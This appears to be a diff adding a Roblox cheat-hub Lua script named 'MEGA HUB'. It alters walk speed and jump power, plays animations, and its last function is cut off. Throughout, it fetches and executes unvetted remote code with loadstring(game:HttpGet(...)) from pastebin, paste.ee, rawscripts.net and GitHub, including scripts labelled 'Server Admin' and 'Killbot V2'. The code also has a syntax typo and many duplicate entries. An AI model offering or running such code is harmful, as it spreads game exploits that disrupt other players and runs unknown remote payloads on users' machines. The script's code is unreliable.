@@ -1,0 +1,1697 @@
+local function waitChar()
+local plr = game.Players.LocalPlayer
+if not plr.Character or not plr.Character:FindFirstChild("HumanoidRootPart") then
+plr.CharacterAdded:Wait()
+repeat task.wait() until plr.Character and plr.Character:FindFirstChild("HumanoidRootPart")
+end
+end
+
+local Library = loadstring(game:HttpGet("https://pastebin.com/raw/uJnieda8"))()
+local Window = Library.CreateLib("MEGA HUB", "DarkTheme")
+
+local MainTab = Window:NewTab("Main")
+local MainSection = MainTab:NewSection("Main")
+
+-- WalkSpeed
+MainSection:NewTextBox("WalkSpeed", "Change how fast your character walks", function(value)
+    local humanoid = game.Players.LocalPlayer.Character and game.Players.LocalPlayer.Character:FindFirstChild("Humanoid")
+    if humanoid then
+        humanoid.WalkSpeed = tonumber(value)
+    end
+end)
+
+-- JumpPower
+MainSection:NewTextBox("JumpPower", "Change how high your character jumps", function(value)
+    local humanoid = game.Players.LocalPlayer.Character and game.Players.LocalPlayer.Character:FindFirstChild("Humanoid")
+    if humanoid then
+        humanoid.JumpPower = tonumber(value)
+    end
+end)
+
+-- HipHeight
+MainSection:NewTextBox("HipHeight", "Change your character's hip height", function(value)
+    local humanoid = game.Players.LocalPlayer.Character and game.Players.LocalPlayer.Character:FindFirstChild("Humanoid")
+    if humanoid then
+        humanoid.HipHeight = tonumber(value)
+    end
+end)
+
+-- Reanimates Tab
+local ReanimateTab = Window:NewTab("Reanimates")
+local Section1 = ReanimateTab:NewSection("100% working Reanimates")
+
+Section1:NewLabel("MyWorld Reanimate")
+Section1:NewButton("Run MyWorld Reanimate", "Executes MyWorld Reanimate script", function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/GeneralScriptz/myworld-reanimate/main/myworld%20reanimate"))()
+end)
+
+-- Client Side Scripts Tab
+local ClientTab = Window:NewTab("Client side scripts")
+local ClientSection = ClientTab:NewSection("Client sides for converting")
+
+ClientSection:NewButton("Run Chara", "Executes Chara Script", function()
+    loadstring(game:HttpGet("https://paste.ee/r/MQdSj"))()
+end)
+
+ClientSection:NewButton("Run John Doe", "Executes John Doe Script", function()
+    loadstring(game:HttpGet("https://rawscripts.net/raw/Client-Replication-John-doe-up-by-gojohdkaisenkt-34198"))()
+end)
+
+ClientSection:NewButton("xester v1", "don't know oo", function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Xester-V1-46145"))()
+end)
+
+ClientSection:NewButton("Ultimate Meme Dance","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Ultimate%20Meme%20Dance"))()
+end)
+
+ClientSection:NewButton("The Warden","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/The%20Warden"))()
+end)
+
+ClientSection:NewButton("Sin Dragon","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Sin%20Dragon"))()
+end)
+
+ClientSection:NewButton("Switcher Wing Master","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Switcher%20Wing%20Master"))()
+end)
+
+ClientSection:NewButton("Server Admin","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Server%20Admin"))()
+end)
+
+ClientSection:NewButton("Psycho Chara","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Psycho%20Chara"))()
+end)
+
+ClientSection:New button("Dual RB Swords","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Dual%20Ultima%20RB%20Swords"))()
+end)
+
+ClientSection:NewButton("Memeus V2","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Memeus%20V2"))()
+end)
+
+ClientSection:NewButton("Lost Hope Scythe","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Lost%20Hope%20Scythe"))()
+end)
+
+ClientSection:NewButton("Killbot V2","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Killbot%20V2"))()
+end)
+
+ClientSection:NewButton("John Doe","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/John%20Doe"))()
+end)
+
+ClientSection:NewButton("Grab Knife V3","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Grab%20Knife%20V3%20(witht%20damage)"))()
+end)
+
+ClientSection:NewButton("Ender","dontknow", function()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/gObl00x/Pendulum-Fixed-AND-Others-Scripts/refs/heads/main/Ender"))()
+end)
+
+ClientSection:NewButton("Run John Doe", "Executes John Doe Script", function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/ONEReverseCard/My-Scripts/main/Netless%20Server%20Admin.md"))()
+end)
+
+ClientSection:NewButton("Shotgun", "kkh", function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Shotgun-46144"))()
+end)
+
+ClientSection:NewButton("Nebula Star Glitcher", "don't know oo", function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Nebula-Star-Glitcher-46143"))()
+end)
+
+ClientSection:NewButton("Krystal Dancer", "don't know oo", function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Krystal-Dance-v3-46140"))()
+end)
+
+ClientSection:NewButton("Sonic Thingy", "don't know oo", function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Sonic-Thingy-46142"))()
+end)
+
+ClientSection:NewButton("Mad jumper ðŸ¥€ ragebait no cap", "don't know oo", function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Jumper-R6-37807"))()
+end)
+
+-- FDless/Netless Tab
+local FDlessTab = Window:NewTab("FDless/Netless")
+local FDSection = FDlessTab:NewSection("coming soon")
+
+-- Animations Tab
+local AnimTab = Window:NewTab("Animations")
+local Section3 = AnimTab:NewSection("FE Animations")
+
+-- Wave
+Section3:NewButton("Wave", "Plays Wave animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507770239"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Point
+Section3:NewButton("Point", "Plays Point animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507770453"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("TE NA TE NA DANCE AHA AH AH", "AH AHA AHAHAH", function()
+loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-Fe-Tenna-Dance-58322"))()
+end)
+
+-- Cheer
+Section3:NewButton("Cheer", "Plays Cheer animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507770677"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Laugh
+Section3:NewButton("Laugh", "Plays Laugh animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507770818"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Dance1
+Section3:NewButton("Dance1", "Plays Dance1 animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507771019"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Dance2
+Section3:NewButton("Dance2", "Plays Dance2 animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507771955"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Dance3
+Section3:NewButton("Dance3", "Plays Dance3 animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507772104"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Sit
+Section3:NewButton("Sit", "Plays Sit animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507768133"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Jump
+Section3:NewButton("Jump", "Plays Jump animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507765000"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Fall
+Section3:NewButton("Fall", "Plays Fall animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507767968"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Climb
+Section3:NewButton("Climb", "Plays Climb animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507765644"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Swim
+Section3:NewButton("Swim", "Plays Swim animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507784897"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Swim Idle
+Section3:NewButton("Swim Idle", "Plays Swim Idle animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507785072"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Tool None
+Section3:NewButton("Tool None", "Plays Tool None animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://507768375"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Tool Slash
+Section3:NewButton("Tool Slash", "Plays Tool Slash animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://522635514"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Tool Lunge
+Section3:NewButton("Tool Lunge", "Plays Tool Lunge animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://522638767"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Dono Walk
+Section3:NewButton("Dono Walk", "Funny donation walk animation", function()
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://13817547456"
+    local track = game.Players.LocalPlayer.Character:WaitForChild("Humanoid"):LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Robot Dance
+Section3:NewButton("Robot Dance", "Performs a robot dance", function()
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://33796059"
+    local track = game.Players.LocalPlayer.Character:WaitForChild("Humanoid"):LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Crouch
+Section3:NewButton("Crouch", "Crouches your character", function()
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://148840371"
+    local track = game.Players.LocalPlayer.Character:WaitForChild("Humanoid"):LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Robot Dance
+Section3:NewButton("Robot Dance", "Performs a robotic dance", function()
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://33796059" -- Classic robot animation
+    local track = game.Players.LocalPlayer.Character:WaitForChild("Humanoid"):LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Crouch
+Section3:NewButton("Crouch", "Makes your character crouch", function()
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://148840371" -- R6 crouch animation
+    local track = game.Players.LocalPlayer.Character:WaitForChild("Humanoid"):LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Head Throw
+Section3:NewButton("Head Throw", "Funny animation that throws your head", function()
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://7421219399" -- Head throw animation (R6)
+    local track = game.Players.LocalPlayer.Character:WaitForChild("Humanoid"):LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Moon Dance
+Section3:NewButton("Moon Dance", "Plays Moon Dance animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://45834924"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Sword Slam
+Section3:NewButton("Sword Slam", "Plays Sword Slam animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://204295235"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Spin Dance
+Section3:NewButton("Spin Dance", "Plays Spin Dance animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://429730430"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Arm Turbine
+Section3:NewButton("Arm Turbine", "Plays Arm Turbine animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://259438880"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Barrel Roll
+Section3:NewButton("Barrel Roll", "Plays Barrel Roll animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://136801964"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Bow Down
+Section3:NewButton("Bow Down", "Plays Bow Down animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://204292303"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Super Faint
+Section3:NewButton("Super Faint", "Plays Super Faint animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://181525546"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Fling Arms", "Plays Fling Arms animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://754656200"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Barrel Roll", "Plays Barrel Roll animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://136801964"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Scared", "Plays Scared animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://180612465"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Insane", "Plays Insane animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://33796059"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Arm Detach", "Plays Arm Detach animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://33169583"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Sword Slice", "Plays Sword Slice animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://35978879"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Insane Arms", "Plays Insane Arms animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://27432691"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Crazy Slash (R15)", "Plays Crazy Slash animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://674871189"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Open", "Plays Open animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://582855105"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("R15 Spinner", "Plays R15 Spinner animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://754658275"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Arms Out", "Plays Arms Out animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://582384156"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Float Slash", "Plays Float Slash animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://717879555"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Weird Zombie", "Plays Weird Zombie animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://708553116"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Down Slash", "Plays Down Slash animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://746398327"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Pull", "Plays Pull animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://675025795"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Circle Arm", "Plays Circle Arm animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://698251653"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Bend", "Plays Bend animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://696096087"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Rotate Slash", "Plays Rotate Slash animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://675025570"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Head Throw", "Plays Head Throw animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://35154961"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Floating Head", "Plays Floating Head animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://121572214"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Crouch", "Plays Crouch animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://182724289"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Floor Crawl", "Plays Floor Crawl animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://282574440"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Dino Walk", "Plays Dino Walk animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://204328711"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Jumping Jacks", "Plays Jumping Jacks animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://429681631"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Loop Head", "Plays Loop Head animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://35154961"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Hero Jump", "Plays Hero Jump animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://184574340"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Faint", "Plays Faint animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://181526230"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Floor Faint", "Plays Floor Faint animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://181525546"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Super Faint", "Plays Super Faint animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://181525546"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Levitate", "Plays Levitate animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://313762630"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Dab", "Plays Dab animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://183412246"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Spin", "Plays Spin animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://188632011"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Float Sit", "Plays Float Sit animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://179224234"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Moving Dance", "Plays Moving Dance animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://429703734"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Weird Move", "Plays Weird Move animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://215384594"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Clone Illusion
+Section3:NewButton("Clone Illusion", "Plays Clone Illusion animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://215384594"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Full Punch
+Section3:NewButton("Full Punch", "Plays Full Punch animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://204062532"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+-- Full Swing
+Section3:NewButton("Full Swing", "Plays Full Swing animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://218504594"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Clone Illusion", "Plays Clone Illusion animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://215384594"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Glitch Levitate", "Plays Glitch Levitate animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://313762630"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Spin Dance", "Plays Spin Dance animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://429730430"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Moon Dance", "Plays Moon Dance animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://45834924"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Full Punch", "Plays Full Punch animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://204062532"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Spin Dance 2", "Plays Spin Dance 2 animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://186934910"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Bow Down", "Plays Bow Down animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://204292303"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Sword Slam", "Plays Sword Slam animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://204295235"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Loop Slam", "Plays Loop Slam animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://204295235"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Mega Insane", "Plays Mega Insane animation", function()
+    local humanoid = game.Players.LocalPlayer.Character:WaitForChild("Humanoid")
+    local anim = Instance.new("Animation")
+    anim.AnimationId = "rbxassetid://184574340"
+    local track = humanoid:LoadAnimation(anim)
+    track:Play()
+end)
+
+Section3:NewButton("Super Punch", "Plays Super Punch animation", function()
